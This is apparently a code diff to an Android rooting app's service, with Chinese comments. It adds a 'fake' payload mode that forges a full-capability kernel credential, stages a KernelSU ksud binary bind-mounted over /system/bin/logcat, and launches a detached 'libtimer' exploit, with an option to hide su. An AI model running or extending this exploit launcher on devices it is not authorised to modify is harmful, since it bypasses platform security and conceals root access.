@@ -35,6 +35,9 @@ class SamTimerUserService(private val context: Context) : IRootService.Stub() {
     /** 设备构建号；有 samtimer/targets/<tag>/ 下的专属载荷时优先用它（issue #40 约定）。 */
     @Volatile private var targetTag: String = ""
 
+    /** 98260 载荷模式：umhpipe（默认）或 fake（伪造 full-capability cred，新内核上 UMH 会被丢）。 */
+    @Volatile private var payloadMode: String = "umhpipe"
+
     companion object {
         private const val WORK_DIR = "/data/local/tmp/w"
         private const val KSUD_STAGE_PATH = "/data/local/tmp/.ksud-stage"
@@ -77,6 +80,11 @@ class SamTimerUserService(private val context: Context) : IRootService.Stub() {
 
     override fun setTargetTag(tag: String) {
         targetTag = tag.trim().uppercase()
+    }
+
+    override fun setPayloadMode(mode: String) {
+        val m = mode.trim().lowercase()
+        if (m == "umhpipe" || m == "fake") payloadMode = m
     }
 
     override fun setDisableModules(disable: Boolean) {
@@ -212,6 +220,19 @@ class SamTimerUserService(private val context: Context) : IRootService.Stub() {
         }
         log(callback, "staged libtimer=${timerBin.length()} uhexec=${uhexec.length()} action=${action.length()} ksud=${ksud.length()}")
         log(callback, "staged $KSUD_STAGE_PATH")
+        if (payloadMode == "fake") {
+            // fake 通道的 worker 会把 /data/local/tmp/w/ksud bind 到 /system/bin/logcat 后
+            // 执行 ksu_stage.sh；e1q/mrlihx 系载荷读 /data/local/tmp/samtimer/ksud。两处都放。
+            val fakeDirs = listOf(File(workDir, "ksud"),
+                File("/data/local/tmp/samtimer/ksud"))
+            var fakeOk = true
+            for (d in fakeDirs) {
+                d.parentFile?.mkdirs()
+                if (!stageAsset(ksudAssetName, d)) fakeOk = false
+            }
+            log(callback, if (fakeOk) "staged fake-mode ksud (w/ksud + samtimer/ksud)"
+                else "warn: fake-mode ksud staging failed")
+        }
 
         try {
             File(TRACE_BUF).writeText("65536\n")
@@ -240,7 +261,7 @@ class SamTimerUserService(private val context: Context) : IRootService.Stub() {
         }
         log(callback, if (hideSuCompat) "hide-su-compat: on (late-load 后 ksud feature set su_compat 0)" else "hide-su-compat: off")
 
-        log(callback, "starting exploit (umhpipe, detached)...")
+        log(callback, "starting exploit ($payloadMode, detached)...")
         // 关键：不要用 ProcessBuilder 直接当子进程。那样 libtimer 的父进程是 UserService，
         // UserService 又挂在 Shizuku/adbd（init service）下面 —— 一次软重启（stop/start）
         // 会把整条链杀掉，parked 页被释放，内核接着就硬重启。
@@ -253,7 +274,7 @@ class SamTimerUserService(private val context: Context) : IRootService.Stub() {
         val launcher = ProcessBuilder(
             "/system/bin/sh",
             "-c",
-            "cd ${workDir.absolutePath} && setsid ./libtimer umhpipe > run.log 2>&1 < /dev/null & echo started",
+            "cd ${workDir.absolutePath} && setsid ./libtimer $payloadMode > run.log 2>&1 < /dev/null & echo started",
         ).redirectErrorStream(true).start()
         runCatching { launcher.waitFor() }
         log(callback, "exploit detached (reparented to init)")
